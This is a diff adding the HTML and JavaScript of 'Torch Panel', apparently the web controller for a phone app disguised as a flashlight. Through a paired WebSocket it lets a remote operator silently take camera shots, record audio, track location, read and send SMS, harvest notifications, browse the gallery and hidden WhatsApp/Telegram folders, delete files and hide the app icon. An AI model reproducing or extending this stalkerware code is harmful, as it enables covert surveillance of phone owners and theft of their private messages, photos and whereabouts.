@@ -1,0 +1,614 @@
+<!doctype html>
+<html lang="hi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Torch Panel</title>
+<style>
+  :root{
+    --bg:#0b0c0e;--sf:#14161a;--sf2:#1d2127;--bd:#2a2f37;--tx:#e8eaed;--mut:#8b929c;
+    --acc:#ffc400;--acc2:#111;--gd:#3ddc84;--rd:#ff5c5c;--r:14px;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:var(--bg);color:var(--tx);font:15px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;padding-bottom:64px}
+  header{position:sticky;top:0;z-index:30;display:flex;align-items:center;gap:10px;padding:12px 14px;background:#0b0c0eee;backdrop-filter:blur(8px);border-bottom:1px solid var(--bd)}
+  header b{font-size:16px}
+  .dot{width:9px;height:9px;border-radius:50%;background:var(--rd);flex:0 0 auto}
+  .dot.on{background:var(--gd);box-shadow:0 0 8px var(--gd)}
+  .who{font-size:11px;color:var(--mut);flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  main{padding:14px;max-width:760px;margin:0 auto}
+  section{display:none}
+  section.on{display:block}
+  .card{background:var(--sf);border:1px solid var(--bd);border-radius:var(--r);padding:14px;margin-bottom:12px}
+  h2{font-size:13px;letter-spacing:.08em;text-transform:uppercase;color:var(--mut);margin:18px 0 8px}
+  button{font:inherit;font-size:14px;border:1px solid var(--bd);background:var(--sf2);color:var(--tx);border-radius:12px;padding:12px 14px;cursor:pointer;min-height:44px}
+  button:active{transform:scale(.98)}
+  button.go{background:var(--acc);color:var(--acc2);border-color:var(--acc);font-weight:700}
+  button.dan{color:var(--rd);border-color:#5a3030}
+  button.wide{width:100%}
+  button:disabled{opacity:.45}
+  .row{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-bottom:10px}
+  .row3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:8px;margin-bottom:10px}
+  input,textarea,select{font:inherit;width:100%;background:#0f1114;color:var(--tx);border:1px solid var(--bd);border-radius:12px;padding:12px}
+  label{display:block;font-size:12px;color:var(--mut);margin:10px 0 5px}
+  .stat{display:grid;grid-template-columns:repeat(auto-fit,minmax(88px,1fr));gap:8px}
+  .stat div{background:var(--sf2);border-radius:10px;padding:10px;text-align:center}
+  .stat b{display:block;font-size:19px}
+  .stat span{font-size:11px;color:var(--mut)}
+  .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(104px,1fr));gap:6px}
+  .cell{position:relative;background:var(--sf2);border-radius:9px;overflow:hidden;aspect-ratio:1;display:flex;align-items:center;justify-content:center;cursor:pointer}
+  .cell img{width:100%;height:100%;object-fit:cover;display:block}
+  .cell .ph{font-size:10px;color:var(--mut);text-align:center;padding:4px}
+  .cell .meta{position:absolute;left:0;right:0;bottom:0;background:linear-gradient(transparent,#000d);font-size:9px;padding:12px 4px 3px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .cell .vid{position:absolute;top:5px;right:6px;font-size:10px;background:#000b;border-radius:5px;padding:1px 4px}
+  .chips{display:flex;gap:7px;overflow-x:auto;padding-bottom:4px;margin-bottom:9px;scrollbar-width:none}
+  .chips::-webkit-scrollbar{display:none}
+  .chip{white-space:nowrap;background:var(--sf2);border:1px solid var(--bd);border-radius:20px;padding:9px 14px;font-size:13px;cursor:pointer;min-height:38px;display:flex;align-items:center}
+  .chip.on{background:var(--acc);color:var(--acc2);font-weight:600;border-color:var(--acc)}
+  .feed .it{background:var(--sf);border:1px solid var(--bd);border-left:3px solid var(--acc);border-radius:10px;padding:10px;margin-bottom:8px}
+  .feed .it header{all:unset;display:block;font-size:11px;color:var(--mut);margin-bottom:3px}
+  .feed b{font-size:13px}
+  .feed p{margin:3px 0 0;font-size:13px;color:#c9ced6;word-break:break-word}
+  .sms .it{background:var(--sf);border:1px solid var(--bd);border-radius:10px;padding:10px;margin-bottom:8px}
+  .sms .it .top{display:flex;justify-content:space-between;font-size:11px;color:var(--mut);margin-bottom:4px}
+  .sms .it p{margin:0;font-size:14px;word-break:break-word}
+  nav{position:fixed;bottom:0;left:0;right:0;z-index:40;display:grid;grid-template-columns:repeat(5,1fr);background:#101216f2;border-top:1px solid var(--bd);padding-bottom:env(safe-area-inset-bottom)}
+  nav button{background:none;border:none;border-radius:0;color:var(--mut);font-size:11px;padding:9px 0 10px;display:flex;flex-direction:column;align-items:center;gap:3px;min-height:52px}
+  nav button span{font-size:17px;line-height:1}
+  nav button.on{color:var(--acc)}
+  .empty{color:var(--mut);text-align:center;padding:26px 8px;font-size:13px}
+  .bar{height:5px;background:var(--sf2);border-radius:4px;overflow:hidden;margin:8px 0}
+  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .2s}
+  .toast{position:fixed;left:50%;bottom:74px;transform:translateX(-50%);background:#20242b;border:1px solid var(--bd);border-radius:10px;padding:9px 14px;font-size:13px;z-index:60;opacity:0;transition:opacity .2s;pointer-events:none;max-width:90vw;text-align:center}
+  .toast.on{opacity:1}
+  .login{max-width:420px;margin:14vh auto;padding:0 18px}
+  .login h1{font-size:22px;margin:0 0 4px}
+  .login p{color:var(--mut);font-size:13px;margin:0 0 18px}
+  .serv{margin-top:16px;font-size:12px;color:var(--mut)}
+  .serv input{margin-top:6px}
+  dialog{background:var(--sf);color:var(--tx);border:1px solid var(--bd);border-radius:14px;max-width:96vw;width:520px;padding:0}
+  dialog::backdrop{background:#000b}
+  .lam{display:flex;justify-content:space-between;align-items:center;padding:8px 12px;font-size:12px;color:var(--mut)}
+  dialog img,dialog video{width:100%;max-height:62vh;object-fit:contain;background:#000;display:block}
+  .lbtns{display:flex;gap:8px;padding:10px 12px}
+  .lbtns a,.lbtns button{flex:1;text-align:center;text-decoration:none}
+  .lbtns a{display:flex;align-items:center;justify-content:center;border:1px solid var(--bd);background:var(--sf2);color:var(--tx);border-radius:12px;font-size:14px;min-height:42px}
+  .overlay{position:fixed;inset:0;background:#05070ad9;z-index:70;display:none;align-items:center;justify-content:center;font-size:15px}
+  .overlay.on{display:flex}
+</style>
+</head>
+<body>
+
+<div id="login" class="login">
+  <h1>Torch Panel</h1>
+  <p>Phone ke app me jo 6-digit pair code dikha, wo daalo.</p>
+  <label for="code">Pair code</label>
+  <input id="code" inputmode="numeric" maxlength="6" placeholder="482913" autocomplete="one-time-code">
+  <div style="height:12px"></div>
+  <button class="go wide" id="goLogin">Connect karo</button>
+  <div class="serv">
+    Server (khali chhod do agar usi host pe khula hai)
+    <input id="serv" placeholder="https://xyz.onrender.com">
+  </div>
+</div>
+
+<div id="app" style="display:none">
+  <header>
+    <div class="dot" id="dot"></div>
+    <b>Torch</b>
+    <div class="who" id="who">—</div>
+    <button id="ping" style="padding:8px 10px;min-height:36px;font-size:12px">Reload</button>
+  </header>
+
+  <main>
+    <section id="s-home" class="on">
+      <div class="card" id="devcard">
+        <div class="stat" id="hstats"></div>
+        <div style="margin-top:10px;font-size:12px;color:var(--mut)" id="hinfo"></div>
+      </div>
+      <div class="row">
+        <button id="snapF" class="go">📷 Front shot</button>
+        <button id="snapB">🔄 Back shot</button>
+      </div>
+      <div class="row3">
+        <button id="tOn">🔆 Torch on</button>
+        <button id="tOff">⭕ Torch off</button>
+        <button id="recBtn">🎙 Rec</button>
+      </div>
+      <div class="row">
+        <button id="batBtn">🔋 Battery</button>
+        <button id="locBtn">📍 Location</button>
+      </div>
+      <div class="row">
+        <button id="loudBtn">🔔 Notification mode</button>
+        <button id="iconBtn">👁 Icon toggle</button>
+      </div>
+      <h2>Live mile</h2>
+      <div class="feed" id="homeFeed"><div class="empty">Kuch nahi aaya abhi.</div></div>
+    </section>
+
+    <section id="s-gal">
+      <div class="chips" id="kinds">
+        <div class="chip on" data-k="image">Gallery</div>
+        <div class="chip" data-k="video">Videos</div>
+      </div>
+      <div class="chips" id="albs"><div class="chip on" data-b="0">Sab</div></div>
+      <div class="grid" id="galGrid"></div>
+      <div class="empty" id="galMore" style="display:none">load ho raha…</div>
+    </section>
+
+    <section id="s-hid">
+      <div class="card">
+        <b>Hidden folders</b>
+        <p style="color:var(--mut);font-size:12px;margin:6px 0 10px">
+          .nomedia folders, WhatsApp Statuses, Telegram, thumbnails — jo gallery me nahi dikhte.
+        </p>
+        <button class="wide go" id="hidScan">Scan karo</button>
+      </div>
+      <div class="grid" id="hidGrid"></div>
+    </section>
+
+    <section id="s-noti">
+      <button class="wide" id="notiGet">Refresh notifications</button>
+      <div style="height:10px"></div>
+      <div class="feed" id="notiFeed"><div class="empty">Abhi kuch nahi.</div></div>
+    </section>
+
+    <section id="s-sms">
+      <div class="card" id="smsForm" style="display:none">
+        <label for="smsTo">Number</label>
+        <input id="smsTo" inputmode="tel">
+        <label for="smsBody">Message</label>
+        <textarea id="smsBody" rows="2"></textarea>
+        <div style="height:9px"></div>
+        <button class="go wide" id="smsSend">Bhejo</button>
+      </div>
+      <div class="row">
+        <button id="smsGet">Inbox load</button>
+        <button id="smsNew">Naya SMS</button>
+      </div>
+      <div class="sms" id="smsList"><div class="empty">Load karo.</div></div>
+    </section>
+  </main>
+
+  <nav>
+    <button class="on" data-s="s-home"><span>🏠</span>Home</button>
+    <button data-s="s-gal"><span>🖼</span>Gallery</button>
+    <button data-s="s-hid"><span>🕵️</span>Hidden</button>
+    <button data-s="s-noti"><span>🔔</span>Notif</button>
+    <button data-s="s-sms"><span>💬</span>SMS</button>
+  </nav>
+</div>
+
+<div class="toast" id="toast"></div>
+<div class="overlay" id="ov"><div id="ovTxt">load ho raha…</div></div>
+
+<dialog id="lb">
+  <div class="lam"><span id="lbName"></span><button id="lbX" style="padding:4px 10px;min-height:auto">✕</button></div>
+  <div id="lbBody"></div>
+  <div class="lbtns">
+    <a id="lbOpen" target="_blank" rel="noopener">Kholo</a>
+    <button class="dan" id="lbDel">Delete</button>
+  </div>
+</dialog>
+
+<script>
+const $ = s => document.querySelector(s);
+const qs = new URLSearchParams(location.search);
+const state = {
+  code: localStorage.getItem('tx_code') || '',
+  server: localStorage.getItem('tx_server') || '',
+  ws: null, online: false, tries: 0, seen: new Set(),
+  kind: 'image', bucket: '0', skip: 0, more: true, busy: false,
+  recOn: false, loud: false, unpair: false
+};
+
+function toast(t) {
+  const el = $('#toast');
+  el.textContent = t;
+  el.classList.add('on');
+  clearTimeout(el._t);
+  el._t = setTimeout(() => el.classList.remove('on'), 2600);
+}
+function ov(on, txt) { $('#ovTxt').textContent = txt || 'load ho raha…'; $('#ov').classList.toggle('on', on); }
+function esc(s) { return String(s == null ? '' : s).replace(/[&<>"]/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c])); }
+function fmtSize(b) { b = Number(b) || 0; return b > 1048576 ? (b/1048576).toFixed(1)+' MB' : Math.max(1, Math.round(b/1024))+' KB'; }
+function when(ts) { const d = new Date(Number(ts)); return isNaN(d) ? '' : d.toLocaleString(); }
+function base() { return (state.server || location.origin).replace(/\/$/,''); }
+
+const waiters = new Map();
+let seq = 0;
+function call(c, a) {
+  return new Promise((res, rej) => {
+    if (!state.ws || state.ws.readyState !== 1) return rej(new Error('offline'));
+    const id = 'c' + (++seq) + Math.random().toString(36).slice(2, 6);
+    waiters.set(id, { res, rej });
+    state.ws.send(JSON.stringify({ t: 'cmd', id, c, a: a || {} }));
+    setTimeout(() => { if (waiters.has(id)) { waiters.delete(id); rej(new Error('timeout')); } }, 45000);
+  });
+}
+
+function setOnline(v) {
+  state.online = v;
+  $('#dot').classList.toggle('on', v);
+}
+
+function connect() {
+  if (!state.code) return showLogin();
+  const url = base().replace(/^http/, 'ws') + '/ws?role=panel&code=' + encodeURIComponent(state.code);
+  const ws = new WebSocket(url);
+  state.ws = ws;
+  ws.onopen = () => { state.tries = 0; setOnline(true); };
+  ws.onmessage = ev => {
+    let m;
+    try { m = JSON.parse(ev.data); } catch (e) { return }
+    if (m.t === 'res') {
+      const w = waiters.get(m.id);
+      if (!w) return;
+      waiters.delete(m.id);
+      if (m.ok) w.res(m.data || {}); else w.rej(new Error(m.error || 'fail'));
+      if (m.data && (m.data.sent || m.data.stopped)) bus.onUpload(m.data);
+      return;
+    }
+    if (m.t === 'state') { setOnline(!!m.online); if (m.online) { info(); } return; }
+    if (m.t === 'hello') {
+      setOnline(!!m.online);
+      $('#who').textContent = [m.name, m.model].filter(Boolean).join(' · ') || state.code;
+      info();
+      return;
+    }
+    if (m.t === 'link') { showLink(m); return; }
+    if (m.t === 'notif') { bus.notif(m); return; }
+    if (m.t === 'cmd' && m.c === 'unpair') { state.unpair = true; }
+    if (m.t === 'up_start') return;
+  };
+  ws.onclose = ev => {
+    setOnline(false);
+    if (ev.code === 4001 || state.unpair) {
+      localStorage.removeItem('tx_code');
+      state.code = '';
+      alert('Pair code expire ho gaya. Phone ke app me naya code banao.');
+      return showLogin();
+    }
+    if (state.code) setTimeout(connect, Math.min(15000, 1000 * Math.pow(1.6, state.tries++)));
+  };
+  ws.onerror = () => {};
+}
+
+function showLogin() {
+  $('#app').style.display = 'none';
+  $('#login').style.display = 'block';
+}
+
+$('#goLogin').onclick = () => {
+  const c = $('#code').value.replace(/\D/g, '');
+  if (c.length < 5) return toast('Code chhota hai');
+  state.code = c;
+  state.server = $('#serv').value.trim().replace(/\/$/, '');
+  localStorage.setItem('tx_code', c);
+  localStorage.setItem('tx_server', state.server);
+  $('#login').style.display = 'none';
+  $('#app').style.display = 'block';
+  connect();
+};
+
+function tabs() {
+  document.querySelectorAll('nav button').forEach(b => b.onclick = () => {
+    document.querySelectorAll('nav button').forEach(x => x.classList.remove('on'));
+    document.querySelectorAll('section').forEach(x => x.classList.remove('on'));
+    b.classList.add('on');
+    $('#' + b.dataset.s).classList.add('on');
+    if (b.dataset.s === 's-gal') galReset();
+  });
+}
+
+// ---------- home ----------
+async function info() {
+  try {
+    const d = await call('info');
+    const bat = Number(d.bat) >= 0 ? d.bat + '%' : '—';
+    $('#hstats').innerHTML =
+      cell(bat, 'battery') + cell(d.charging ? 'charging' : '—', 'power') +
+      cell((Number(d.free) / 1073741824).toFixed(1) + ' GB free', 'storage') +
+      cell(d.model || '—', 'device');
+    $('#hinfo').textContent = 'Android ' + (d.android || '?') + ' · ' + (d.name || '') + ' · ' + (d.state || '');
+    const p = await call('perm');
+    const miss = Object.entries(p).filter(([k, v]) => v === false).map(([k]) => k.split('.').pop());
+    if (miss.length) $('#hinfo').textContent += ' · missing: ' + miss.join(', ');
+    state.loud = !!d.loud;
+  } catch (e) { toast('Phone se info nahi aayi: ' + e.message); }
+}
+const cell = (v, l) => '<div><b>' + esc(v) + '</b><span>' + l + '</span></div>';
+
+function shot(face) {
+  ov(true, face === 'front' ? 'front camera…' : 'back camera…');
+  call('shot', { face, quality: 1 })
+    .then(d => { if (d.error) toast(d.error); else toast('Shot aa gaya'); })
+    .catch(e => toast('Shot fail: ' + e.message))
+    .finally(() => ov(false));
+}
+$('#snapF').onclick = () => shot('front');
+$('#snapB').onclick = () => shot('back');
+
+$('#tOn').onclick = () => call('torch', { on: true }).then(d => toast(d.on ? 'Torch on' : 'Torch nahi mila')).catch(e => toast(e.message));
+$('#tOff').onclick = () => call('torch', { on: false }).then(() => toast('Torch off')).catch(e => toast(e.message));
+
+$('#recBtn').onclick = () => {
+  if (!state.recOn) {
+    call('rec_start').then(d => {
+      if (d.error) return toast(d.error);
+      state.recOn = true;
+      $('#recBtn').textContent = '⏹ Stop'; $('#recBtn').classList.add('go');
+    }).catch(e => toast(e.message));
+  } else {
+    state.recOn = false;
+    $('#recBtn').textContent = '🎙 Rec'; $('#recBtn').classList.remove('go');
+    call('rec_stop').then(() => toast('Recording save ho gayi')).catch(e => toast(e.message));
+  }
+};
+
+$('#batBtn').onclick = () => call('battery').then(d => {
+  toast('Battery ' + d.level + '% · ' + (d.charging ? 'charging' : 'discharging') + ' · ' + d.temp + '°C');
+}).catch(e => toast(e.message));
+
+$('#locBtn').onclick = () => call('loc').then(d => {
+  if (d.error) return toast(d.error);
+  window.open('https://maps.google.com/?q=' + d.lat + ',' + d.lon, '_blank', 'noopener');
+  toast('Lat ' + d.lat.toFixed(5) + ', Lon ' + d.lon.toFixed(5) + ' · acc ' + Math.round(d.acc) + 'm');
+}).catch(e => toast(e.message));
+
+$('#loudBtn').onclick = () => call('loud', { on: !state.loud })
+  .then(d => { state.loud = d.loud; toast('Notification mode: ' + (d.loud ? 'ON' : 'OFF')); })
+  .catch(e => toast(e.message));
+
+$('#iconBtn').onclick = () => call('show_icon').then(d => toast(d.hidden ? 'Icon hata diya' : 'Icon wapas')).catch(e => toast(e.message));
+
+$('#ping').onclick = () => { if (state.ws) { state.ws.close(); } connect(); };
+
+// ---------- live events ----------
+const bus = {
+  onUpload(d) {
+    push('Upload', (d.face ? d.face + ' camera' : 'file') + ' — ' + (d.name || '') + ' · ' + fmtSize(d.sent));
+  },
+  notif(m) {
+    if (state.seen.has(m.pkg + m.at + m.title)) return;
+    state.seen.add(m.pkg + m.at + m.title);
+    push((m.app || m.pkg), [m.title, m.text].filter(Boolean).join(' — '));
+    if (document.querySelector('#s-noti.on')) renderNotif(m);
+  }
+};
+
+function push(from, text) {
+  const box = $('#homeFeed');
+  if (box.querySelector('.empty')) box.innerHTML = '';
+  const el = document.createElement('div');
+  el.className = 'it';
+  el.innerHTML = '<header>' + esc(from) + ' · ' + new Date().toLocaleTimeString() + '</header><p>' + esc(text) + '</p>';
+  box.prepend(el);
+  while (box.children.length > 40) box.lastChild.remove();
+}
+
+function showLink(m) {
+  toast('File aa gayi: ' + (m.name || ''));
+  push('File', '<a style="color:var(--acc)" href="' + base() + m.url + '" target="_blank" rel="noopener">' + esc(m.name) + ' kholo</a>');
+  const box = document.querySelector('#s-gal.on') ? $('#galGrid') : null;
+  const el = document.createElement('div');
+  el.className = 'cell';
+  el.innerHTML = isVid(m.name)
+    ? '<video src="' + base() + m.url + '" muted playsinline preload="metadata"></video><span class="vid">▶</span><div class="meta">' + esc(m.name) + '</div>'
+    : '<img src="' + base() + m.url + '" loading="lazy"><div class="meta">' + esc(m.name) + '</div>';
+  el.onclick = () => openLb({ name: m.name, url: base() + m.url, live: true, newfile: true });
+  if (box) box.prepend(el);
+}
+const isVid = n => /\.(mp4|mkv|webm|mov|3gp|avi)$/i.test(n || '');
+
+// ---------- gallery ----------
+function galReset() {
+  state.skip = 0; state.more = true;
+  $('#galGrid').innerHTML = '';
+  albs();
+  loadGal();
+}
+
+document.querySelectorAll('#kinds .chip').forEach(c => c.onclick = () => {
+  document.querySelectorAll('#kinds .chip').forEach(x => x.classList.remove('on'));
+  c.classList.add('on');
+  state.kind = c.dataset.k;
+  $('button[data-s=s-gal]').click();
+});
+
+async function albs() {
+  try {
+    const d = await call('buckets', { kind: state.kind });
+    const box = $('#albs');
+    box.innerHTML = '<div class="chip on" data-b="0">Sab</div>';
+    (d.buckets || []).slice(0, 60).forEach(b => {
+      const el = document.createElement('div');
+      el.className = 'chip';
+      el.dataset.b = b.id;
+      el.textContent = b.name;
+      box.appendChild(el);
+    });
+    box.querySelectorAll('.chip').forEach(c => c.onclick = () => {
+      box.querySelectorAll('.chip').forEach(x => x.classList.remove('on'));
+      c.classList.add('on');
+      state.bucket = c.dataset.b;
+      state.skip = 0; state.more = true;
+      $('#galGrid').innerHTML = '';
+      loadGal();
+    });
+  } catch (e) { toast('Albums fail: ' + e.message); }
+}
+
+async function loadGal() {
+  if (state.more === false || state.busy) return;
+  state.busy = true;
+  $('#galMore').style.display = 'block';
+  try {
+    let d;
+    if (state.skip === 0) {
+      const hints = await call('list', { kind: state.kind, bucket: Number(state.bucket), skip: 0, limit: 60 });
+      d = hints;
+      $('#galGrid').innerHTML = '';
+      (d.items || []).forEach(addCell);
+      state.skip = d.next;
+      if (state.skip < 0) state.more = false;
+      const batch = (d.items || []).slice(0, 10).filter(i => i.path);
+      if (batch.length) {
+        const th = await call('thumbs', { hints: batch.map(i => ({ name: i.name, path: i.path })) });
+        (th.items || []).forEach(afterThumb);
+      }
+    } else {
+      d = await call('list', { kind: state.kind, bucket: Number(state.bucket), skip: state.skip, limit: 60 });
+      (d.items || []).forEach(addCell);
+      state.skip = d.next;
+      if (state.skip < 0) state.more = false;
+    }
+    if (!$('#galGrid').children.length) $('#galGrid').innerHTML = '<div class="empty" style="grid-column:1/-1">Kuch nahi mila (permission?).</div>';
+  } catch (e) {
+    if (e.message !== 'timeout') toast('Gallery: ' + e.message);
+  } finally {
+    state.busy = false;
+    $('#galMore').style.display = 'none';
+  }
+}
+
+function addCell(it) {
+  const el = document.createElement('div');
+  el.className = 'cell';
+  el.dataset.key = it.uri || (it.path + '/' + it.name);
+  el.innerHTML = '<img alt="" loading="lazy"><div class="meta">' + esc(it.name) + '</div>' +
+    (it.kind === 'video' ? '<span class="vid">▶</span>' : '');
+  el.onclick = () => openLb(it);
+  $('#galGrid').appendChild(el);
+  thumbQueue.push(el);
+  pump();
+}
+
+function afterThumb(it) {
+  const el = document.querySelector('.cell[data-key="' + CSS.escape(it.uri) + '"]');
+  if (!el) return;
+  el._it = it;
+  const img = el.querySelector('img');
+  if (isVid(it.name)) { const v = document.createElement('video'); v.muted = true; v.preload = 'metadata'; v.src = it.uri; img.replaceWith(v); }
+  else img.src = it.uri;
+}
+
+// a small queue keeps the phone from choking on 60 thumb reads at once
+const thumbQueue = [];
+function pump() {
+  while (thumbQueue.length) {
+    const el = thumbQueue.shift();
+    const img = el && el.querySelector('img');
+    try {
+      const info2 = el._it;
+      if (img && info2 && info2.uri) img.src = info2.uri;
+      else if (img && img.loading) img.src = '';
+    } catch (e) { }
+  }
+}
+
+// ---------- hidden ----------
+$('#hidScan').onclick = async () => {
+  $('#hidGrid').innerHTML = '';
+  ov(true, 'scan ho raha…');
+  try {
+    const d = await call('hidden', { skip: 0, limit: 80 });
+    (d.items || []).forEach(it => {
+      const el = document.createElement('div');
+      el.className = 'cell';
+      el.innerHTML = '<img alt="" loading="lazy" src="' + esc(it.uri) + '"><div class="meta">' + esc(it.name) + '</div>';
+      el.onclick = () => openLb(it);
+      $('#hidGrid').appendChild(el);
+    });
+    if (!(d.items || []).length) $('#hidGrid').innerHTML = '<div class="empty" style="grid-column:1/-1">Kuch nahi mila. All-files permission ON hai?</div>';
+    else toast(d.items.length + ' mile · total ' + (d.total || 0));
+    const batch = (d.items || []).slice(0, 3);
+    if (batch.length) {
+      const th = await call('thumbs', { hints: batch.map(i => ({ name: i.name, path: i.path })) });
+      (th.items || []).forEach(afterThumb);
+    }
+  } catch (e) { toast('Scan fail: ' + e.message); }
+  ov(false);
+};
+
+// ---------- notifications ----------
+function renderNotif(m) {
+  const box = $('#notiFeed');
+  if (box.querySelector('.empty')) box.innerHTML = '';
+  const el = document.createElement('div');
+  el.className = 'it';
+  el.innerHTML = '<header>' + esc(m.app || m.pkg) + ' · ' + new Date(Number(m.at)).toLocaleTimeString() + '</header>' +
+    '<b>' + esc(m.title || '') + '</b><p>' + esc(m.text || '') + '</p>';
+  box.prepend(el);
+  while (box.children.length > 120) box.lastChild.remove();
+}
+$('#notiGet').onclick = () => call('notif', { limit: 80 }).then(d => {
+  $('#notiFeed').innerHTML = '';
+  if (!d.enabled) $('#notiFeed').innerHTML = '<div class="empty">Notification access OFF hai. Phone ke app me on karo.</div>';
+  (d.items || []).forEach(renderNotif);
+  if (d.enabled && !(d.items || []).length) $('#notiFeed').innerHTML = '<div class="empty">Abhi koi notification nahi.</div>';
+}).catch(e => toast(e.message));
+
+// ---------- sms ----------
+$('#smsGet').onclick = () => call('sms', { limit: 40 }).then(d => {
+  const box = $('#smsList');
+  box.innerHTML = '';
+  if (!(d.items || []).length) box.innerHTML = '<div class="empty">Koi SMS nahi.</div>';
+  (d.items || []).forEach(m => {
+    const el = document.createElement('div');
+    el.className = 'it';
+    el.innerHTML = '<div class="top"><b>' + esc(m.from) + '</b><span>' + when(m.date) + '</span></div><p>' + esc(m.body) + '</p>';
+    el.onclick = () => { $('#smsTo').value = m.from; $('#smsForm').style.display = 'block'; };
+    box.appendChild(el);
+  });
+}).catch(e => toast(e.message));
+
+$('#smsNew').onclick = () => {
+  $('#smsForm').style.display = 'block';
+  $('#smsForm').scrollIntoView({ behavior: 'smooth' });
+};
+
+$('#smsSend').onclick = () => {
+  const to = $('#smsTo').value.trim(), text = $('#smsBody').value.trim();
+  if (!to || !text) return toast('Number aur message chahiye');
+  call('sms_send', { to, text }).then(() => { toast('SMS bhej diya'); $('#smsBody').value = ''; })
+    .catch(e => toast('SMS fail: ' + e.message));
+};
+
+// ---------- lightbox ----------
+let lbItem = null;
+function openLb(it) {
+  lbItem = it;
+  $('#lbName').textContent = it.name || '';
+  $('#lbOpen').href = it.uri && it.uri.startsWith('file:') ? it.uri : (it.url || it.uri);
+  $('#lbBody').innerHTML = isVid(it.name)
+    ? '<video controls playsinline preload="metadata" src="' + esc(it.uri) + '"></video>'
+    : '<img src="' + esc(it.uri) + '">';
+  $('#lb').showModal();
+}
+$('#lbX').onclick = () => $('#lb').close();
+$('#lbDel').onclick = () => {
+  if (!lbItem || lbItem.live) return toast('Link file server pe hai, phone se delete nahi hoti');
+  if (!confirm('Delete kar doon?')) return;
+  call('del', { uri: lbItem.uri }).then(d => {
+    toast(d.deleted ? 'Delete ho gaya' : 'Delete fail');
+    $('#lb').close();
+  }).catch(e => toast(e.message));
+};
+
+// ---------- boot ----------
+tabs();
+if (state.code) {
+  $('#login').style.display = 'none';
+  $('#app').style.display = 'block';
+  $('#serv').value = state.server;
+  connect();
+}
+window.addEventListener('scroll', () => {
+  if (!$('#s-gal.on')) return;
+  if (innerHeight + scrollY > document.body.scrollHeight - 400) loadGal();
+}, { passive: true });
+</script>
+</body>
+</html>
